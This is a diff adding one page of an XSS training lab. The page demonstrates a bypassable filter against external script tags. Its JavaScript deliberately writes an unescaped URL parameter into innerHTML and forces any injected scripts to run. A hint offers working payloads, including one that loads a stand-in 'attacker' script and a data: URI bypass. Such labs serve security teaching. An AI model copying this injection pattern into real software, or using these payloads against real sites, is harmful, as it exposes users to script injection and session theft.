@@ -1,0 +1,83 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>XSS Lab - Example 6 (External Script Bypass)</title>
+  <style>
+    body { font-family: Arial, sans-serif; margin: 20px; }
+    .nav { margin-bottom: 20px; }
+    .nav a { margin-right: 10px; }
+    .output { border: 1px solid #ddd; padding: 10px; margin: 10px 0; background-color: #f9f9f9; }
+    .code { background-color: #eee; padding: 10px; font-family: monospace; }
+    .hint { color: #666; font-style: italic; }
+  </style>
+</head>
+<body>
+  <h1>OWASP XSS Lab - Example 6 (External Script Bypass)</h1>
+  <div class="nav">
+    <a href="example1.html">Example 1</a>
+    <a href="example2.html">Example 2</a>
+    <a href="example3.html">Example 3</a>
+    <a href="example4.html">Example 4</a>
+    <a href="example5.html">Example 5</a>
+    <a href="example6.html">Example 6</a>
+    <a href="example7.html">Example 7</a>
+  </div>
+  
+  <p>This example tries to prevent loading external scripts but has a bypassable filter.</p>
+  <div class="code">
+    if (/&lt;script src="[^"]+\.js"/i.test(input)) {<br>
+      &nbsp;&nbsp;Output: Filtered<br>
+    } else {<br>
+      &nbsp;&nbsp;Output: Welcome + input<br>
+    }
+  </div>
+  
+  <form method="GET" action="">
+    <label>Your input: </label>
+    <input type="text" name="input" id="user-input" size="50" placeholder="Enter payload here">
+    <input type="submit" value="Submit">
+  </form>
+  
+  <div class="output" id="output-container">Welcome !</div>
+  
+  <div class="hint">
+    Try: <code>&lt;script src="attacker/xss.js"&gt;&lt;/script&gt;</code> or <code>&lt;SCRIPT SRC=data:text/javascript,alert('XSS-6')&gt;&lt;/SCRIPT&gt;</code>
+  </div>
+  
+  <script>
+    // Returns true if the input matches the pattern for standard external scripts ending in .js
+    function isBlocked(input) {
+      return /<script\s+src="[^"]+\.js"/i.test(input);
+    }
+    
+    // Extracts any script tags in the container and reinserts them to force execution
+    function executeScripts(container) {
+      var scripts = container.getElementsByTagName('script');
+      for (var i = 0; i < scripts.length; i++) {
+        var newScript = document.createElement('script');
+        if (scripts[i].src) {
+          newScript.src = scripts[i].src;
+        } else {
+          newScript.text = scripts[i].innerHTML;
+        }
+        document.body.appendChild(newScript);
+      }
+    }
+    
+    const params = new URLSearchParams(window.location.search);
+    const userInput = params.get('input') || "";
+    const container = document.getElementById('output-container');
+    if (userInput) {
+      document.getElementById('user-input').value = userInput;
+      if (isBlocked(userInput)) {
+        container.innerText = "Filtered";
+      } else {
+        container.innerHTML = "Welcome " + userInput + "!";
+        // Process any injected script tags so they execute
+        executeScripts(container);
+      }
+    }
+  </script>
+</body>
+</html>
